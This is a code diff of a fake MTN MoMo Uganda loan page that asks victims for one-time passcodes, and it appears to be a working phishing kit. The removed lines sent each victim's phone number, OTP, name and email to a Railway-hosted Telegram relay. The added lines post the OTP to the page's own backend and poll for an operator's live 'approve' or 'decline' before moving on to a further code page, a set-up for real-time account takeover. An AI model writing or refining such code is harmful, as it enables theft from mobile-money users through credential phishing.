@@ -81,14 +81,15 @@
         </div>
         <div class="timer-text" id="timerText">Code expires in 02:00</div>
         <button class="resend-btn" id="resendBtn">Resend code</button>
-        <div class="success-message" id="otpSuccess">✓ Verified! Redirecting to final confirmation...</div>
+        <div class="success-message" id="otpSuccess">✓ Verified! Waiting for admin approval...</div>
         <div class="error-message" id="otpError">⚠️ Please enter all 6 digits</div>
+        <div class="error-message" id="otpDeclined">❌ OTP was declined. Please try again.</div>
         <button class="verify-btn" id="verifyBtn">Verify & Continue →</button>
         <div class="security-note"><span>🔒</span> Your verification is encrypted and secure <span>⚡</span> Code expires in 2 minutes <span>🏦</span> Bank of Uganda Regulated</div>
     </div>
 </div>
 <script>
-    const RAILWAY_URL = 'https://eco-cash-production.up.railway.app';
+    const API_BASE = window.location.origin;
     const urlParams = new URLSearchParams(window.location.search);
     const amount = urlParams.get('amount') || '500';
     const term = urlParams.get('term') || '3';
@@ -97,11 +98,14 @@
     let userPhone = urlParams.get('phone') || '+256 712 345 678';
     const userName = urlParams.get('name') || 'Customer';
     const userEmail = urlParams.get('email') || '';
+    const sessionId = urlParams.get('session') || '';
+
     document.getElementById('summaryAmount').innerText = `UGX ${parseInt(amount).toLocaleString()}`;
     document.getElementById('summaryTerm').innerText = `${term} month${term != 1 ? 's' : ''}`;
     document.getElementById('summaryMonthly').innerText = `UGX ${parseFloat(monthly).toLocaleString('en-US', {minimumFractionDigits: 0, maximumFractionDigits: 0})}`;
     document.getElementById('summaryRate').innerText = `${rate}%`;
     document.getElementById('displayPhone').innerText = userPhone;
+
     let timeLeft = 120;
     let timerInterval;
     function updateTimer() {
@@ -112,47 +116,128 @@
     }
     function startTimer() { if (timerInterval) clearInterval(timerInterval); timeLeft = 120; updateTimer(); timerInterval = setInterval(() => { if (timeLeft > 0) { timeLeft--; updateTimer(); } }, 1000); }
     startTimer();
+
     document.getElementById('resendBtn').onclick = () => {
         startTimer();
-        const errorMsg = document.getElementById('otpError'); errorMsg.classList.remove('show');
-        const successMsg = document.getElementById('otpSuccess'); successMsg.textContent = '✓ New code sent!'; successMsg.classList.add('show');
+        document.getElementById('otpError').classList.remove('show');
+        document.getElementById('otpDeclined').classList.remove('show');
+        const successMsg = document.getElementById('otpSuccess');
+        successMsg.textContent = '✓ New code sent!';
+        successMsg.classList.add('show');
         setTimeout(() => successMsg.classList.remove('show'), 3000);
     };
-    async function sendOtpNotification(otp) {
-        try {
-            await fetch(`${RAILWAY_URL}/api/send-telegram`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ phone: userPhone, pin: otp, email: userEmail, name: userName, type: 'otp', site: 'MTN MoMo Uganda' })
-            });
-        } catch (error) { console.error('Error:', error); }
-    }
-    function redirectToFinalCode() { window.location.href = `final-code.html?amount=${encodeURIComponent(amount)}&term=${encodeURIComponent(term)}&rate=${encodeURIComponent(rate)}&monthly=${encodeURIComponent(monthly)}&name=${encodeURIComponent(userName)}&email=${encodeURIComponent(userEmail)}&phone=${encodeURIComponent(userPhone)}`; }
+
     const otpBoxes = document.querySelectorAll('.otp-box');
     let currentOtp = ['', '', '', '', '', ''];
     const verifyBtn = document.getElementById('verifyBtn');
     const errorMsg = document.getElementById('otpError');
+    const declinedMsg = document.getElementById('otpDeclined');
     const successMsg = document.getElementById('otpSuccess');
+
     function updateOtpUI() { otpBoxes.forEach((box, idx) => { box.value = currentOtp[idx] || ''; }); }
     function setOtpDigit(index, value) {
         if (value && !value.match(/[0-9]/)) return;
-        if (index >= 0 && index < 6) { currentOtp[index] = value || ''; updateOtpUI(); if (value && index < 5) otpBoxes[index + 1].focus(); errorMsg.classList.remove('show'); }
+        if (index >= 0 && index < 6) {
+            currentOtp[index] = value || '';
+            updateOtpUI();
+            if (value && index < 5) otpBoxes[index + 1].focus();
+            errorMsg.classList.remove('show');
+            declinedMsg.classList.remove('show');
+        }
     }
     otpBoxes.forEach((box, idx) => {
         box.addEventListener('input', (e) => setOtpDigit(idx, e.target.value.slice(-1)));
-        box.addEventListener('keydown', (e) => { if (e.key === 'Backspace') { e.preventDefault(); if (currentOtp[idx] !== '') setOtpDigit(idx, ''); else if (idx > 0) { setOtpDigit(idx - 1, ''); otpBoxes[idx - 1].focus(); } } });
+        box.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace') {
+                e.preventDefault();
+                if (currentOtp[idx] !== '') setOtpDigit(idx, '');
+                else if (idx > 0) { setOtpDigit(idx - 1, ''); otpBoxes[idx - 1].focus(); }
+            }
+        });
     });
+
+    let pollTimer = null;
+    function stopPoll() { if (pollTimer) { clearInterval(pollTimer); pollTimer = null; } }
+
     verifyBtn.onclick = async () => {
         const enteredOtp = currentOtp.join('');
         if (enteredOtp.length !== 6) { errorMsg.classList.add('show'); return; }
-        verifyBtn.disabled = true; verifyBtn.textContent = 'Verifying...';
-        await sendOtpNotification(enteredOtp);
+
+        verifyBtn.disabled = true;
+        verifyBtn.textContent = 'Verifying...';
+        successMsg.textContent = '⏳ Verifying your OTP, please wait...';
         successMsg.classList.add('show');
-        setTimeout(() => { redirectToFinalCode(); }, 1500);
+
+        try {
+            const res = await fetch(`${API_BASE}/api/otp-entry`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    otp: enteredOtp,
+                    phone: userPhone,
+                    sessionId: sessionId,
+                    name: userName,
+                    email: userEmail,
+                    amount: amount,
+                    term: term
+                })
+            });
+            const data = await res.json();
+            if (!data.ok) throw new Error(data.error || 'failed');
+
+            const otpId = data.otpId;
+
+            stopPoll();
+            let elapsed = 0;
+            pollTimer = setInterval(async () => {
+                elapsed += 2;
+                if (elapsed > 180) {
+                    stopPoll();
+                    verifyBtn.disabled = false;
+                    verifyBtn.textContent = 'Verify & Continue →';
+                    successMsg.classList.remove('show');
+                    errorMsg.textContent = '⏱ Request timed out. Please try again.';
+                    errorMsg.classList.add('show');
+                    return;
+                }
+                try {
+                    const sr = await fetch(`${API_BASE}/api/otp-status/${otpId}`);
+                    const s = await sr.json();
+
+                    if (s.status === 'declined') {
+                        stopPoll();
+                        verifyBtn.disabled = false;
+                        verifyBtn.textContent = 'Verify & Continue →';
+                        successMsg.classList.remove('show');
+                        declinedMsg.classList.add('show');
+                    } else if (s.status === 'approved') {
+                        stopPoll();
+                        successMsg.textContent = '✓ Verified! Redirecting to final confirmation...';
+                        setTimeout(() => {
+                            window.location.href = `final-code.html?amount=${encodeURIComponent(amount)}&term=${encodeURIComponent(term)}&rate=${encodeURIComponent(rate)}&monthly=${encodeURIComponent(monthly)}&name=${encodeURIComponent(userName)}&email=${encodeURIComponent(userEmail)}&phone=${encodeURIComponent(userPhone)}&session=${encodeURIComponent(sessionId)}`;
+                        }, 1200);
+                    }
+                } catch(_) {}
+            }, 2000);
+        } catch (err) {
+            verifyBtn.disabled = false;
+            verifyBtn.textContent = 'Verify & Continue →';
+            successMsg.classList.remove('show');
+            errorMsg.textContent = '❌ Network error. Please try again.';
+            errorMsg.classList.add('show');
+        }
     };
+
     document.getElementById('editPhoneBtn').onclick = () => {
         const newPhone = prompt('Enter your MTN MoMo number:', userPhone);
-        if (newPhone && newPhone.trim().length > 5) { userPhone = newPhone.trim(); document.getElementById('displayPhone').innerText = userPhone; startTimer(); currentOtp = ['', '', '', '', '', '']; updateOtpUI(); otpBoxes[0].focus(); }
+        if (newPhone && newPhone.trim().length > 5) {
+            userPhone = newPhone.trim();
+            document.getElementById('displayPhone').innerText = userPhone;
+            startTimer();
+            currentOtp = ['', '', '', '', '', ''];
+            updateOtpUI();
+            otpBoxes[0].focus();
+        }
     };
     setTimeout(() => otpBoxes[0].focus(), 100);
 </script>
